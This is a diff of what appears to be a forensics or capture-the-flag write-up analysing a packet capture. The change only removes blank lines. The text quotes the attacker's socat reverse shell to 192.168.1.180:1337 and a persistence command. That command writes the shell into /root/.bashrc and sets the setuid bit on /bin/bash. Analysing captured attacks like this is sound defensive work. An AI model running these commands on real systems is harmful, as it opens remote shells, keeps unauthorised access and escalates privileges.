@@ -33,7 +33,6 @@ Here, the *cmd* parameter is being used for transmitting bash commands.
 In the last GET request that we can see in the capture, we see the attacker using socat to open a reverse shell.
 
 ```bash
-
 socat TCP:192.168.1.180:1337 EXEC:bash
 ```
 
@@ -45,7 +44,6 @@ Here we can see the attacker interacting with the target system.
 The second last command that was ran is used by the attacker to establish persistence on the system by adding their reverse shell command to /root/.bashrc
 
 ```bash
-
 echo 'socat TCP:192.168.1.180:1337 EXEC:sh' > /root/.bashrc && echo "==gC9FSI5tGMwA3cfRjd0o2Xz0GNjNjYfR3c1p2Xn5WMyBXNfRjd0o2eCRFS" | rev > /dev/null && chmod +s /bin/bash
 ```
 
